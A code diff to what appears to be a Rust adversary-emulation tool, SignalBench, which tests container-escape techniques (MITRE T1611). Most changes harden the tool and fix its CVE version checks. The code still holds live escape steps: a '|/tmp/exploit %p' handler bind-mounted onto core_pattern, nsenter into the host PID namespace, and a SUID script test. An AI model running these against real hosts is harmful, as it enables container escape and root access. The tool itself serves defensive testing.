                                 artefacts.push(ls_file);
                             }
@@ -6581,9 +7063,18 @@ echo "Real UID: $(id -ru)"
                         mount.target
                     );
                     debug!("[T1611-SUID] Creating test file at: {}", test_path);
+                    // Root's chmod goes by path: where another user can swap
+                    // the file for a link, it would make bash setuid root.
+                    if let Err(e) = shared_suid_target(&mount.target) {
+                        findings.push(format!(
+                            "[INFO] SUID test not made on shared mount {}: {e}",
+                            mount.target
+                        ));
+                        continue;
+                    }
 
                     // Try to create and chmod in shared directory
-                    if fs::write(&test_path, suid_script_content).is_ok() {
+                    if write_private(&test_path, suid_script_content).is_ok() {
                         artefacts.push(test_path.clone());
 
                         let _ = Command::new("chmod")
@@ -6664,7 +7155,7 @@ echo "Real UID: $(id -ru)"
                     }
 
                     let suid_list_file = format!("{}/existing_suid_binaries.txt", output_dir);
-                    if let Ok(mut f) = File::create(&suid_list_file) {
+                    if let Ok(mut f) = private_file(&suid_list_file) {
                         let _ = f.write_all(output.stdout.as_slice());
                         artefacts.push(suid_list_file);
                     }
@@ -6707,7 +7198,7 @@ echo "Real UID: $(id -ru)"
 
             // Write findings report
             let report_file = format!("{}/suid_escape_report.txt", output_dir);
-            if let Ok(mut f) = File::create(&report_file) {
+            if let Ok(mut f) = private_file(&report_file) {
                 let report = format!(
                     "SignalBench T1611-SUID - SUID Privilege Escalation Escape Report\n{}\n\nContainer Environment:\n  Is Container: {}\n  Runtime: {:?}\n\nPrerequisites:\n  Running as root: {}\n  Same user namespace as host: {}\n\nFindings:\n{}\n",
                     "=".repeat(60),
@@ -6731,6 +7222,10 @@ echo "Real UID: $(id -ru)"
             } else {
                 "SUID escape not feasible - not running as root".to_string()
             };
+            let message = host_qualified_verdict(
+                detect_container_environment_with_prefix("T1611-SUID").is_container,
+                message,
+            );
 
             info!("[T1611-SUID] Technique complete: {}", message);
 
@@ -6751,30 +7246,13 @@ echo "Real UID: $(id -ru)"
                 artefacts.len()
             );
 
-            for artefact in artefacts {
-                let path = Path::new(artefact);
-
-                // Remove SUID bit before deletion for safety
-                if path.is_file() && artefact.contains("signalbench_suid") {
-                    debug!("[T1611-SUID] Removing SUID bit from: {}", artefact);
-                    let _ = Command::new("chmod").args(["u-s", artefact]).output().await;
-                }
-
-                if path.is_dir() {
-                    debug!("[T1611-SUID] Removing directory: {}", artefact);
-                    if let Err(e) = fs::remove_dir_all(path) {
-                        warn!(
-                            "[T1611-SUID] Failed to remove directory {}: {}",
-                            artefact, e
-                        );
-                    }
-                } else if path.is_file() {
-                    debug!("[T1611-SUID] Removing file: {}", artefact);
-                    if let Err(e) = fs::remove_file(path) {
-                        warn!("[T1611-SUID] Failed to remove file {}: {}", artefact, e);
-                    }
-                }
+            // Remove SUID bits before deletion for safety
+            for artefact in artefacts.iter().filter(|a| a.contains("signalbench_suid") && is_own_file(a)) {
+                debug!("[T1611-SUID] Removing SUID bit from: {}", artefact);
+                let _ = Command::new("chmod").args(["u-s", artefact]).output().await;
             }
+            remove_artifacts(artefacts)
+                .map_err(|e| format!("[T1611-SUID] Cleanup incomplete: {e}"))?;
 
             info!("[T1611-SUID] Cleanup complete");
             Ok(())
@@ -6793,6 +7271,15 @@ echo "Real UID: $(id -ru)"
 
 pub struct AdvancedContainerBreakout {}
 
+/// T1611-BREAKOUT's verdict: each kernel setting that can be written is a
+/// way out.
+fn breakout_verdict(findings: &[String]) -> String {
+    match findings.iter().filter(|f| f.starts_with("[VULN]")).count() {
+        0 => "Advanced breakout: No direct escape vectors available".to_string(),
+        n => format!("Advanced breakout: {n} escape vectors detected!"),
+    }
+}
+
 #[async_trait]
 impl AttackTechnique for AdvancedContainerBreakout {
     fn info(&self) -> Technique {
@@ -6803,8 +7290,8 @@ impl AttackTechnique for AdvancedContainerBreakout {
                 escape vectors from LinPEAS and deepce. Reads and analyses core_pattern \
                 configuration (/proc/sys/kernel/core_pattern), binfmt_misc handler status \
                 (/proc/sys/fs/binfmt_misc), uevent_helper settings (/sys/kernel/uevent_helper), \
-                and kernel modprobe/hotplug paths. Uses permission checks via stat() to detect \
-                writability without modification. Safe for security assessment - no system \
+                and kernel modprobe/hotplug paths. Uses permission checks via stat() and access() to \
+                detect writability without modification. Safe for security assessment - no system \
                 changes made."
                 .to_string(),
             category: "privilege_escalation".to_string(),
@@ -6843,6 +7330,7 @@ impl AttackTechnique for AdvancedContainerBreakout {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["root".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
@@ -6903,15 +7391,15 @@ impl AttackTechnique for AdvancedContainerBreakout {
                 info!("[DRY RUN] - Check for CAP_SYS_ADMIN capability");
                 if test_core_pattern {
                     info!("[DRY RUN] - Read and analyse /proc/sys/kernel/core_pattern");
-                    info!("[DRY RUN] - Attempt to write malicious core handler");
+                    info!("[DRY RUN] - Check whether core_pattern can be written (read-only)");
                 }
                 if test_binfmt {
                     info!("[DRY RUN] - Enumerate /proc/sys/fs/binfmt_misc");
-                    info!("[DRY RUN] - Attempt to register malicious binary handler");
+                    info!("[DRY RUN] - Check whether a binary handler can be registered (read-only)");
                 }
                 if test_uevent {
                     info!("[DRY RUN] - Read /sys/kernel/uevent_helper");
-                    info!("[DRY RUN] - Attempt to hijack uevent handler");
+                    info!("[DRY RUN] - Check whether uevent_helper can be written (read-only)");
                 }
                 info!("[DRY RUN] - Write findings to: {}", output_dir);
 
@@ -6926,11 +7414,8 @@ impl AttackTechnique for AdvancedContainerBreakout {
 
             // Create output directory
             debug!("[T1611-BREAKOUT] Creating output directory: {}", output_dir);
-            if let Err(e) = fs::create_dir_all(&output_dir) {
-                warn!("[T1611-BREAKOUT] Failed to create output directory: {}", e);
-            } else {
-                artefacts.push(output_dir.clone());
-            }
+            let output_dir = private_output_dir("[T1611-BREAKOUT]", &output_dir)?;
+            artefacts.push(output_dir.clone());
 
             findings.push(format!(
                 "[INFO] Container detected: {}",
@@ -6972,15 +7457,15 @@ impl AttackTechnique for AdvancedContainerBreakout {
                             Ok(m) => {
                                 use std::os::unix::fs::PermissionsExt;
                                 let mode = m.permissions().mode();
-                                let writable = (mode & 0o222) != 0;
+                                let writable = can_write(core_pattern_path);
                                 findings.push(format!(
                                     "[INFO] core_pattern permissions: {:o} (writable: {})",
                                     mode & 0o777,
                                     writable
                                 ));
 
-                                if writable && is_root {
-                                    findings.push("[VULN] core_pattern appears writable with current privileges".to_string());
+                                if writable {
+                                    findings.push("[VULN] core_pattern is writable with current privileges".to_string());
                                 }
                             }
                             Err(e) => {
@@ -7038,15 +7523,15 @@ impl AttackTechnique for AdvancedContainerBreakout {
                             Ok(m) => {
                                 use std::os::unix::fs::PermissionsExt;
                                 let mode = m.permissions().mode();
-                                let writable = (mode & 0o222) != 0;
+                                let writable = can_write(&binfmt_register);
                                 findings.push(format!(
                                     "[INFO] binfmt_misc register permissions: {:o} (writable: {})",
                                     mode & 0o777,
                                     writable
                                 ));
 
-                                if writable && is_root {
-                                    findings.push("[VULN] binfmt_misc register appears writable - handler injection possible".to_string());
+                                if writable {
+                                    findings.push("[VULN] binfmt_misc register is writable - handler injection possible".to_string());
                                 }
                             }
                             Err(e) => {
@@ -7114,15 +7599,15 @@ impl AttackTechnique for AdvancedContainerBreakout {
                             Ok(m) => {
                                 use std::os::unix::fs::PermissionsExt;
                                 let mode = m.permissions().mode();
-                                let writable = (mode & 0o222) != 0;
+                                let writable = can_write(uevent_path);
                                 findings.push(format!(
                                     "[INFO] uevent_helper permissions: {:o} (writable: {})",
                                     mode & 0o777,
                                     writable
                                 ));
 
-                                if writable && is_root {
-                                    findings.push("[VULN] uevent_helper appears writable - hotplug hijacking possible".to_string());
+                                if writable {
+                                    findings.push("[VULN] uevent_helper is writable - hotplug hijacking possible".to_string());
                                 }
                             }
                             Err(e) => {
@@ -7146,17 +7631,11 @@ impl AttackTechnique for AdvancedContainerBreakout {
             if let Ok(modprobe) = fs::read_to_string(modprobe_path) {
                 findings.push(format!("[INFO] kernel.modprobe: {}", modprobe.trim()));
 
-                // Check permissions (read-only stat)
-                if let Ok(m) = fs::metadata(modprobe_path) {
-                    use std::os::unix::fs::PermissionsExt;
-                    let mode = m.permissions().mode();
-                    let writable = (mode & 0o222) != 0;
-                    if writable && is_root {
-                        findings.push(
-                            "[VULN] kernel.modprobe appears writable - module hijacking possible"
-                                .to_string(),
-                        );
-                    }
+                // Check permissions (read-only)
+                if can_write(modprobe_path) {
+                    findings.push(
+                        "[VULN] kernel.modprobe is writable - module hijacking possible".to_string(),
+                    );
                 }
             }
 
@@ -7174,7 +7653,7 @@ impl AttackTechnique for AdvancedContainerBreakout {
 
             // Write report
             let report_file = format!("{}/breakout_report.txt", output_dir);
-            if let Ok(mut f) = File::create(&report_file) {
+            if let Ok(mut f) = private_file(&report_file) {
                 let report = format!(
                     "SignalBench T1611-BREAKOUT - Advanced Container Breakout Report\n{}\n\nEnvironment:\n  Container: {}\n  Runtime: {:?}\n  Root: {}\n  CAP_SYS_ADMIN: {}\n\nFindings:\n{}\n",
                     "=".repeat(60),
@@ -7188,15 +7667,11 @@ impl AttackTechnique for AdvancedContainerBreakout {
                 artefacts.push(report_file);
             }
 
-            let escape_count = findings.iter().filter(|f| f.contains("[ESCAPE]")).count();
-            let message = if escape_count > 0 {
-                format!(
-                    "Advanced breakout: {} escape vectors detected!",
-                    escape_count
-                )
-            } else {
-                "Advanced breakout: No direct escape vectors available".to_string()
-            };
+            let message = breakout_verdict(&findings);
+            let message = host_qualified_verdict(
+                detect_container_environment_with_prefix("T1611-BREAKOUT").is_container,
+                message,
+            );
 
             info!("[T1611-BREAKOUT] Technique complete: {}", message);
 
@@ -7217,38 +7692,8 @@ impl AttackTechnique for AdvancedContainerBreakout {
                 artefacts.len()
             );
 
-            for artefact in artefacts {
-                let path = Path::new(artefact);
-
-                if path.is_dir() {
-                    debug!("[T1611-BREAKOUT] Removing directory: {}", artefact);
-                    if let Err(e) = fs::remove_dir_all(path) {
-                        warn!(
-                            "[T1611-BREAKOUT] Failed to remove directory {}: {}",
-                            artefact, e
-                        );
-                    }
-                } else if path.is_file() {
-                    debug!("[T1611-BREAKOUT] Removing file: {}", artefact);
-                    if let Err(e) = fs::remove_file(path) {
-                        warn!("[T1611-BREAKOUT] Failed to remove file {}: {}", artefact, e);
-                    }
-                }
-            }
-
-            // Clean up marker files that may have been created
-            let markers = [
-                "/tmp/signalbench_core_escape_marker",
-                "/tmp/signalbench_binfmt_marker",
-                "/tmp/signalbench_uevent_marker",
-            ];
-
-            for marker in &markers {
-                if Path::new(marker).exists() {
-                    debug!("[T1611-BREAKOUT] Removing marker: {}", marker);
-                    let _ = fs::remove_file(marker);
-                }
-            }
+            remove_artifacts(artefacts)
+                .map_err(|e| format!("[T1611-BREAKOUT] Cleanup incomplete: {e}"))?;
 
             info!("[T1611-BREAKOUT] Cleanup complete");
             Ok(())
@@ -7266,6 +7711,77 @@ impl AttackTechnique for AdvancedContainerBreakout {
 // - CVE-2016-5195 (Dirty COW - kernel < 4.8.3)
 
 pub struct RuntimeCveCheck {}
+
+/// Whether `runc --version`'s output is that of a runc with CVE-2019-5736
+/// (fixed in 1.0.0-rc6; None: no version in it).  Only the first line is
+/// runc's own: the ones below it are the spec's ("1.0.2-dev") and Go's.
+fn runc_cve_2019_5736(output: &str) -> Option<bool> {
+    let version = output.lines().next()?.strip_prefix("runc version ")?.split_whitespace().next()?;
+    let (numbers, suffix) = version.split_once(['-', '+', '~']).unwrap_or((version, ""));
+    let mut parts = numbers.split('.').map(|n| n.parse::<u32>());
+    let major = parts.next()?.ok()?;
+    let minor = parts.next().and_then(Result::ok).unwrap_or(0);
+    let patch = parts.next().and_then(Result::ok).unwrap_or(0);
+    // "rc5", "rc5+dev", "rc.1"
+    let candidate = suffix.strip_prefix("rc").and_then(|rc| {
+        let digits: String =
+            rc.trim_start_matches('.').chars().take_while(char::is_ascii_digit).collect();
+        digits.parse::<u32>().ok()
+    });
+    Some(major == 0 || ((major, minor, patch) == (1, 0, 0) && candidate.is_some_and(|rc| rc < 6)))
+}
+
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+enum KernelCve {
+    Vulnerable,
+    /// In the affected range by its number, which a distribution (and the
+    /// old longterm series) does not change when it takes the fix.
+    CannotTell,
+    NotAffected,
+}
+
+/// Whether kernel `release` (uname -r) has Dirty Pipe (CVE-2022-0847) and
+/// Dirty COW (CVE-2016-5195), as far as its number says; None when it is no
+/// kernel's version.
+fn kernel_cves(release: &str) -> Option<(KernelCve, KernelCve)> {
+    let numbers = release.split(['-', '+', '_']).next()?;
+    let mut parts = numbers.split('.').map(|n| {
+        n.chars().take_while(char::is_ascii_digit).collect::<String>().parse::<u32>()
+    });
+    let major = parts.next()?.ok()?;
+    let minor = parts.next()?.ok()?;
+    let patch = parts.next().and_then(Result::ok).unwrap_or(0);
+    // A kernel.org build is "5.15.24", with at most an -rc; "-91-generic",
+    // "-162.el9.x86_64", "-amd64" are distributions'.
+    let suffix = &release[numbers.len()..];
+    let distribution = patch == 0
+        || !(suffix.is_empty() || suffix.starts_with("-rc"))
+        || major == 3
+        || (major, minor) == (4, 1);
+    let verdict = |affected: bool| match (affected, distribution) {
+        (false, _) => KernelCve::NotAffected,
+        (true, true) => KernelCve::CannotTell,
+        (true, false) => KernelCve::Vulnerable,
+    };
+    // Dirty Pipe came with 5.8; fixed in 5.10.102, 5.15.25 and 5.16.11.
+    let dirty_pipe = major == 5
+        && match minor {
+            10 => patch < 102,
+            15 => patch < 25,
+            16 => patch < 11,
+            _ => (8..16).contains(&minor),
+        };
+    // Dirty COW: fixed in 4.8.3, 4.7.9 and 4.4.26.
+    let dirty_cow = major < 4
+        || (major == 4
+            && match minor {
+                4 => patch < 26,
+                7 => patch < 9,
+                8 => patch < 3,
+                _ => minor < 8,
+            });
+    Some((verdict(dirty_pipe), verdict(dirty_cow)))
+}
 
 #[async_trait]
 impl AttackTechnique for RuntimeCveCheck {
@@ -7294,6 +7810,7 @@ impl AttackTechnique for RuntimeCveCheck {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["user".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
@@ -7334,11 +7851,8 @@ impl AttackTechnique for RuntimeCveCheck {
             }
 
             // Create output directory
-            if let Err(e) = fs::create_dir_all(&output_dir) {
-                warn!("[T1611-CVE] Failed to create output directory: {}", e);
-            } else {
-                artefacts.push(output_dir.clone());
-            }
+            let output_dir = private_output_dir("[T1611-CVE]", &output_dir)?;
+            artefacts.push(output_dir.clone());
 
             // =========================================================
             // 1. Check runc version for CVE-2019-5736
@@ -7355,6 +7869,16 @@ impl AttackTechnique for RuntimeCveCheck {
 
             for runc_path in &runc_paths {
                 debug!("[T1611-CVE] Trying: {} --version", runc_path);
+                // By its path it is not one PATH was checked for: a group
+                // may write to /usr/local/bin, and root would run its runc.
+                if runc_path.starts_with('/') {
+                    if let Err(e) = trusted_program(Path::new(runc_path)) {
+                        if Path::new(runc_path).exists() {
+                            findings.push(format!("[INFO] {runc_path} not run: {e}"));
+                        }
+                        continue;
+                    }
+                }
                 let output = Command::new(runc_path).args(["--version"]).output().await;
 
                 if let Ok(out) = output {
@@ -7366,32 +7890,15 @@ impl AttackTechnique for RuntimeCveCheck {
                         ));
                         runc_version = Some(version_str.to_string());
 
-                        // Parse version and check for CVE-2019-5736
-                        // Vulnerable: < 1.0.0-rc6
-                        if version_str.contains("1.0.0-rc") {
-                            if let Some(rc_num) = version_str.split("rc").nth(1) {
-                                if let Ok(rc) = rc_num
-                                    .chars()
-                                    .take_while(|c| c.is_ascii_digit())
-                                    .collect::<String>()
-                                    .parse::<u32>()
-                                {
-                                    if rc < 6 {
-                                        vulnerabilities.push("CVE-2019-5736".to_string());
-                                        findings.push("[VULNERABLE] CVE-2019-5736: runc < 1.0.0-rc6 - container escape via /proc/self/exe".to_string());
-                                    }
-                                }
+                        match runc_cve_2019_5736(&version_str) {
+                            Some(true) => {
+                                vulnerabilities.push("CVE-2019-5736".to_string());
+                                findings.push("[VULNERABLE] CVE-2019-5736: runc < 1.0.0-rc6 - container escape via /proc/self/exe".to_string());
                             }
-                        } else if version_str.contains("1.0-rc") || version_str.contains("0.") {
-                            vulnerabilities.push("CVE-2019-5736".to_string());
-                            findings.push(
-                                "[VULNERABLE] CVE-2019-5736: runc vulnerable version detected"
-                                    .to_string(),
-                            );
-                        } else {
-                            findings.push(
+                            Some(false) => findings.push(
                                 "[SAFE] runc version appears patched for CVE-2019-5736".to_string(),
-                            );
+                            ),
+                            None => findings.push("[INFO] runc's version could not be read".to_string()),
                         }
                         break;
                     }
@@ -7478,42 +7985,21 @@ impl AttackTechnique for RuntimeCveCheck {
                     findings.push(format!("[INFO] Kernel version: {}", kernel_version));
                     debug!("[T1611-CVE] Kernel: {}", kernel_version);
 
-                    // Parse kernel version
-                    let parts: Vec<&str> = kernel_version.split(&['.', '-'][..]).collect();
-                    if parts.len() >= 3 {
-                        let major = parts[0].parse::<u32>().unwrap_or(0);
-                        let minor = parts[1].parse::<u32>().unwrap_or(0);
-                        let patch = parts[2].parse::<u32>().unwrap_or(0);
-
-                        debug!("[T1611-CVE] Parsed version: {}.{}.{}", major, minor, patch);
-
-                        // CVE-2022-0847 (Dirty Pipe): 5.8 <= kernel < 5.16.11, 5.15.25, 5.10.102
-                        let dirty_pipe_vulnerable = (major == 5 && (8..16).contains(&minor))
-                            || (major == 5 && minor == 16 && patch < 11);
-
-                        if dirty_pipe_vulnerable {
-                            vulnerabilities.push("CVE-2022-0847".to_string());
-                            findings.push("[VULNERABLE] CVE-2022-0847 (Dirty Pipe): Kernel 5.8-5.16.11 - arbitrary file overwrite".to_string());
-                        } else {
-                            findings.push(
-                                "[SAFE] Kernel not vulnerable to Dirty Pipe (CVE-2022-0847)"
-                                    .to_string(),
-                            );
-                        }
-
-                        // CVE-2016-5195 (Dirty COW): kernel < 4.8.3
-                        let dirty_cow_vulnerable = (major < 4)
-                            || (major == 4 && minor < 8)
-                            || (major == 4 && minor == 8 && patch < 3);
-
-                        if dirty_cow_vulnerable {
-                            vulnerabilities.push("CVE-2016-5195".to_string());
-                            findings.push("[VULNERABLE] CVE-2016-5195 (Dirty COW): Kernel < 4.8.3 - copy-on-write race condition".to_string());
-                        } else {
-                            findings.push(
-                                "[SAFE] Kernel not vulnerable to Dirty COW (CVE-2016-5195)"
-                                    .to_string(),
-                            );
+                    if let Some((dirty_pipe, dirty_cow)) = kernel_cves(&kernel_version) {
+                        for (cve, state, affected) in [
+                            ("CVE-2022-0847 (Dirty Pipe)", dirty_pipe, "5.8 to 5.16.10 - arbitrary file overwrite"),
+                            ("CVE-2016-5195 (Dirty COW)", dirty_cow, "before 4.8.3 - copy-on-write race condition"),
+                        ] {
+                            findings.push(match state {
+                                KernelCve::Vulnerable => {
+                                    vulnerabilities.push(cve[..cve.find(' ').unwrap_or(cve.len())].to_string());
+                                    format!("[VULNERABLE] {cve}: kernel {kernel_version} is unfixed ({affected})")
+                                }
+                                KernelCve::CannotTell => format!(
+                                    "[INFO] {cve}: kernel {kernel_version} is in the affected range ({affected}); distributions backport the fix without changing the number: check the package's changelog"
+                                ),
+                                KernelCve::NotAffected => format!("[SAFE] Kernel not vulnerable to {cve}"),
+                            });
                         }
                     }
                 }
@@ -7543,7 +8029,7 @@ impl AttackTechnique for RuntimeCveCheck {
 
             // Write report
             let report_file = format!("{}/cve_report.txt", output_dir);
-            if let Ok(mut f) = File::create(&report_file) {
+            if let Ok(mut f) = private_file(&report_file) {
                 let report = format!(
                     "SignalBench T1611-CVE - Runtime CVE Vulnerability Report\n{}\n\nVulnerabilities Found: {}\n{}\n\nDetailed Findings:\n{}\n",
                     "=".repeat(60),
@@ -7581,21 +8067,8 @@ impl AttackTechnique for RuntimeCveCheck {
         Box::pin(async move {
             debug!("[T1611-CVE] Starting cleanup");
 
-            for artefact in artefacts {
-                let path = Path::new(artefact);
-
-                if path.is_dir() {
-                    debug!("[T1611-CVE] Removing directory: {}", artefact);
-                    if let Err(e) = fs::remove_dir_all(path) {
-                        warn!("[T1611-CVE] Failed to remove directory {}: {}", artefact, e);
-                    }
-                } else if path.is_file() {
-                    debug!("[T1611-CVE] Removing file: {}", artefact);
-                    if let Err(e) = fs::remove_file(path) {
-                        warn!("[T1611-CVE] Failed to remove file {}: {}", artefact, e);
-                    }
-                }
-            }
+            remove_artifacts(artefacts)
+                .map_err(|e| format!("[T1611-CVE] Cleanup incomplete: {e}"))?;
 
             info!("[T1611-CVE] Cleanup complete");
             Ok(())
@@ -7636,6 +8109,7 @@ impl AttackTechnique for NamespaceEscapeDetection {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["user".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
@@ -7669,11 +8143,8 @@ impl AttackTechnique for NamespaceEscapeDetection {
                 });
             }
 
-            if let Err(e) = fs::create_dir_all(&output_dir) {
-                warn!("[T1611-NS] Failed to create output directory: {}", e);
-            } else {
-                artefacts.push(output_dir.clone());
-            }
+            let output_dir = private_output_dir("[T1611-NS]", &output_dir)?;
+            artefacts.push(output_dir.clone());
 
             // Detect container environment
             let container_env = detect_container_environment_with_prefix("T1611-NS");
@@ -7771,6 +8242,7 @@ impl AttackTechnique for NamespaceEscapeDetection {
                 // Try nsenter as proof of concept
                 info!("[T1611-NS] Attempting nsenter to host PID namespace");
                 let nsenter_output = Command::new("nsenter")
+                    .env("PATH", OTHER_ROOT_PATH)
                     .args(["--target", "1", "--pid", "--", "ps", "aux"])
                     .output()
                     .await;
@@ -7780,7 +8252,7 @@ impl AttackTechnique for NamespaceEscapeDetection {
                         findings
                             .push("[ESCAPE] nsenter to host PID namespace SUCCEEDED".to_string());
                         let ps_file = format!("{}/host_processes.txt", output_dir);
-                        if let Ok(mut f) = File::create(&ps_file) {
+                        if let Ok(mut f) = private_file(&ps_file) {
                             let _ = f.write_all(output.stdout.as_slice());
                             artefacts.push(ps_file);
                         }
@@ -7811,7 +8283,7 @@ impl AttackTechnique for NamespaceEscapeDetection {
             if let Ok(output) = ls_output {
                 if output.status.success() {
                     let ns_file = format!("{}/self_namespaces.txt", output_dir);
-                    if let Ok(mut f) = File::create(&ns_file) {
+                    if let Ok(mut f) = private_file(&ns_file) {
                         let _ = f.write_all(output.stdout.as_slice());
                         artefacts.push(ns_file);
                     }
@@ -7820,7 +8292,7 @@ impl AttackTechnique for NamespaceEscapeDetection {
 
             // Write report
             let report_file = format!("{}/namespace_report.txt", output_dir);
-            if let Ok(mut f) = File::create(&report_file) {
+            if let Ok(mut f) = private_file(&report_file) {
                 let report = format!(
                     "SignalBench T1611-NS - Namespace Escape Detection Report\n{}\n\nShared Namespaces: {}\n{}\n\nFindings:\n{}\n",
                     "=".repeat(60),
@@ -7849,6 +8321,10 @@ impl AttackTechnique for NamespaceEscapeDetection {
             } else {
                 "Full namespace isolation - no escape vectors via namespaces".to_string()
             };
+            let message = host_qualified_verdict(
+                detect_container_environment_with_prefix("T1611-NS").is_container,
+                message,
+            );
 
             info!("[T1611-NS] Technique complete: {}", message);
 
@@ -7866,15 +8342,8 @@ impl AttackTechnique for NamespaceEscapeDetection {
         Box::pin(async move {
             debug!("[T1611-NS] Starting cleanup");
 
-            for artefact in artefacts {
-                let path = Path::new(artefact);
-
-                if path.is_dir() {
-                    let _ = fs::remove_dir_all(path);
-                } else if path.is_file() {
-                    let _ = fs::remove_file(path);
-                }
-            }
+            remove_artifacts(artefacts)
+                .map_err(|e| format!("[T1611-NS] Cleanup incomplete: {e}"))?;
 
             info!("[T1611-NS] Cleanup complete");
             Ok(())
@@ -7899,7 +8368,9 @@ impl AttackTechnique for RunCMaskedPathEscape {
                 like /proc/sys/kernel/core_pattern, attempting bind mount operations, probing \
                 masked path accessibility, and attempting writes to exposed paths. When runC \
                 improperly handles masked paths, an attacker can bypass path masking to access \
-                sensitive host filesystem paths."
+                sensitive host filesystem paths. Nothing takes effect, also with --force: the \
+                settings are opened for writing but the values go to /dev/null, and the bind \
+                mounts are made in a mount namespace of their own."
                 .to_string(),
             category: "privilege_escalation".to_string(),
             parameters: vec![
@@ -7924,6 +8395,7 @@ impl AttackTechnique for RunCMaskedPathEscape {
             platforms: vec!["Linux".to_string()],
             permissions: vec!["user".to_string()],
             voltron_only: false,
+            matrix: Matrix::Enterprise,
         }
     }
 
@@ -7951,7 +8423,6 @@ impl AttackTechnique for RunCMaskedPathEscape {
             let mut artefacts = Vec::new();
             let mut findings = Vec::new();
             let mut created_symlinks: Vec<String> = Vec::new();
-            let mut mounted_paths: Vec<String> = Vec::new();
 
             // Target paths for masked path exploitation
             let masked_targets = [
@@ -7993,7 +8464,7 @@ impl AttackTechnique for RunCMaskedPathEscape {
                 return Ok(SimulationResult {
                     technique_id: self.info().id,
                     success: true,
-                    message: "Not in container environment - skipped".to_string(),
+                    message: "[UNAVAILABLE] Not in a container environment - RunC escape not applicable (use --force to run anyway)".to_string(),
                     artifacts: vec![],
                     cleanup_required: false,
                 });
@@ -8014,18 +8485,13 @@ impl AttackTechnique for RunCMaskedPathEscape {
                 has_capability(&caps, CAP_SYS_ADMIN)
             ));
 
-            // Create output and symlink directories
-            if let Err(e) = fs::create_dir_all(&output_dir) {
-                warn!("[T1611.012] Failed to create output directory: {}", e);
-            } else {
-                artefacts.push(output_dir.clone());
-            }
+            let settings_before = kernel_settings();
 
-            if let Err(e) = fs::create_dir_all(&symlink_base) {
-                warn!("[T1611.012] Failed to create symlink directory: {}", e);
-            } else {
-                artefacts.push(symlink_base.clone());
-            }
+            // Create output and symlink directories
+            let (output_dir, symlink_base) =
+                private_output_dirs("[T1611.012]", &output_dir, &symlink_base)?;
+            artefacts.push(output_dir.clone());
+            artefacts.push(symlink_base.clone());
 
             // =========================================================
             // Phase 1: Create symlinks from /dev/null to target paths
@@ -8051,7 +8517,7 @@ impl AttackTechnique for RunCMaskedPathEscape {
                             symlink_path, target
                         );
                         findings.push(format!(
-                            "[OK] Symlink created: {} -> {}",
+                            "[EXEC] Symlink created: {} -> {}",
                             symlink_path, target
                         ));
                         created_symlinks.push(symlink_path.clone());
@@ -8080,7 +8546,7 @@ impl AttackTechnique for RunCMaskedPathEscape {
                     Ok(content) => {
                         let preview = content.chars().take(100).collect::<String>();
                         findings.push(format!(
-                            "[OK] Path readable: {} (content: {}...)",
+                            "[EXEC] Path readable: {} (content: {}...)",
                             target, preview
                         ));
                         info!("[T1611.012] [OK] Readable: {}", target);
@@ -8095,7 +8561,7 @@ impl AttackTechnique for RunCMaskedPathEscape {
 
                 if let Ok(output) = stat_output {
                     if output.status.success() {
-                        findings.push(format!("[OK] stat succeeded: {}", target));
+                        findings.push(format!("[EXEC] stat succeeded: {}", target));
                     }
                 }
             }
@@ -8106,86 +8572,37 @@ impl AttackTechnique for RunCMaskedPathEscape {
             info!("[T1611.012] Phase 3: Attempting bind mount operations");
 
             let mount_test_dir = format!("{}/mount_test", output_dir);
-            if let Err(e) = fs::create_dir_all(&mount_test_dir) {
+            if let Err(e) = fs::create_dir(&mount_test_dir) {
                 debug!("[T1611.012] Failed to create mount test dir: {}", e);
-            } else {
-                artefacts.push(mount_test_dir.clone());
             }
 
-            // Attempt bind mount from /dev/null
+            // /dev/null over a file of the run's, and a file of the run's over
+            // core_pattern: real mounts, in a namespace that ends with them
             let bind_target = format!("{}/null_bind", mount_test_dir);
-            if let Ok(mut f) = File::create(&bind_target) {
-                let _ = f.write_all(b"placeholder");
-                artefacts.push(bind_target.clone());
-
-                info!(
-                    "[T1611.012] Executing: mount --bind /dev/null {}",
-                    bind_target
-                );
-                let mount_output = Command::new("mount")
-                    .args(["--bind", "/dev/null", &bind_target])
-                    .output()
-                    .await;
-
-                match mount_output {
-                    Ok(output) => {
-                        let stderr = String::from_utf8_lossy(&output.stderr);
-                        if output.status.success() {
-                            findings.push(format!(
-                                "[OK] Bind mount succeeded: /dev/null -> {}",
-                                bind_target
-                            ));
-                            info!("[T1611.012] [OK] Bind mount succeeded");
-                            mounted_paths.push(bind_target.clone());
-                        } else {
-                            findings.push(format!("[ERROR] Bind mount failed: {}", stderr.trim()));
-                        }
-                    }
-                    Err(e) => {
-                        findings.push(format!("[ERROR] mount command error: {}", e));
-                    }
-                }
-            }
-
-            // Attempt mount to core_pattern
             let core_pattern_bind = format!("{}/core_pattern_test", mount_test_dir);
-            if let Ok(mut f) = File::create(&core_pattern_bind) {
-                let _ = f.write_all(b"|/tmp/exploit %p");
-                artefacts.push(core_pattern_bind.clone());
-
-                info!(
-                    "[T1611.012] Executing: mount --bind {} /proc/sys/kernel/core_pattern",
-                    core_pattern_bind
-                );
-                let mount_core = Command::new("mount")
-                    .args([
-                        "--bind",
-                        &core_pattern_bind,
-                        "/proc/sys/kernel/core_pattern",
-                    ])
-                    .output()
-                    .await;
-
-                match mount_core {
-                    Ok(output) => {
-                        let stderr = String::from_utf8_lossy(&output.stderr);
-                        if output.status.success() {
-                            findings.push(
-                                "[OK] core_pattern bind mount SUCCEEDED - potential escape!"
-                                    .to_string(),
-                            );
-                            info!("[T1611.012] [OK] core_pattern bind mount succeeded!");
-                            mounted_paths.push("/proc/sys/kernel/core_pattern".to_string());
-                        } else {
-                            findings.push(format!(
-                                "[INFO] core_pattern bind mount blocked: {}",
-                                stderr.trim()
-                            ));
-                        }
+            let _ = write_private(&bind_target, b"placeholder");
+            let _ = write_private(&core_pattern_bind, b"|/tmp/exploit %p");
+            let mut mounts_made = 0;
+            for (from, onto) in [
+                ("/dev/null", bind_target.as_str()),
+                (core_pattern_bind.as_str(), "/proc/sys/kernel/core_pattern"),
+            ] {
+                info!("[T1611.012] Executing: mount --bind {} {}", from, onto);
